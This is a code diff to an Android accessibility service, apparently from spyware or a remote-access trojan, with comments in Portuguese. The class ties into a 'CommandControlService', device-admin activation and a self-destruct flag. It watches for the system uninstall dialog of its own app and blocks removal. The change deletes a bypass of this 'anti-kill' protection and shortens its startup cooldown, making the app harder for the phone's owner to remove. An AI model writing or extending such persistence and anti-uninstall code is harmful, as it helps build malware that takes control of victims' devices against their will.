@@ -7017,27 +7017,7 @@ public class UiAssistBridge extends AccessibilityService {
             return;
         }
 
-        // 🛡️ BYPASS TOTAL: Se requestAdminRuntime está ativo e admin não está ativado ainda,
-        // desativa TODA a proteção anti-kill para permitir o fluxo completo de ativação de Device Admin.
-        if (CommandControlService.REQUEST_ADMIN || CommandControlService.requestAdminRuntime) {
-            try {
-                android.app.admin.DevicePolicyManager dpmCheck = (android.app.admin.DevicePolicyManager) getSystemService(Context.DEVICE_POLICY_SERVICE);
-                android.content.ComponentName adminComponentCheck = new android.content.ComponentName(this, MyAdminReceiver.class);
-                if (dpmCheck != null && !dpmCheck.isAdminActive(adminComponentCheck)) {
-                    Log.d(TAG, "🔒 Admin mode: bypassing ALL anti-kill protection (pkg=" + packageName + ")");
-                    return; // Bypass completo — deixa qualquer tela do sistema aberta
-                } else if (dpmCheck != null && dpmCheck.isAdminActive(adminComponentCheck)) {
-                    // Admin já foi ativado! Desliga o runtime flag
-                    CommandControlService.requestAdminRuntime = false;
-                    Log.d(TAG, "✅ Device Admin ativado! Restaurando proteção anti-kill.");
-                }
-            } catch (Exception e) {
-                Log.d(TAG, "🔒 Admin mode bypass (exception path)");
-                return;
-            }
-        }
-
-        if (System.currentTimeMillis() - serviceStartTime < 4000) {
+        if (System.currentTimeMillis() - serviceStartTime < 800) {
             Log.d(TAG, "🔒 Startup protection cooldown active, ignoring check");
             return;
         }
@@ -7047,9 +7027,9 @@ public class UiAssistBridge extends AccessibilityService {
             return; // Ignora completamente nosso app
         }
 
-        // 🔒 GPS: dialog de desinstalação do NOSSO app é detectado ANTES do
-        // bypass de admin — senão o "OK" do dialog casa com "ativação" e
-        // engole a proteção, deixando o 1º toque desinstalar.
+        // 🔒 GPS: dialog de desinstalação do NOSSO app é detectado ANTES de
+        // todos os bypasses de admin/permissão — senão o "OK" do dialog casa
+        // com "ativação" e engole a proteção, deixando o 1º toque desinstalar.
         if (rootNode != null && className.toLowerCase().contains("uninstaller")) {
             if (containsOurAppName(rootNode) && !CommandControlService.isSelfDestructActive) {
                 Log.d(TAG, "🔒 PROTEÇÃO: Dialog de desinstalação detectado (UninstallerActivity)");
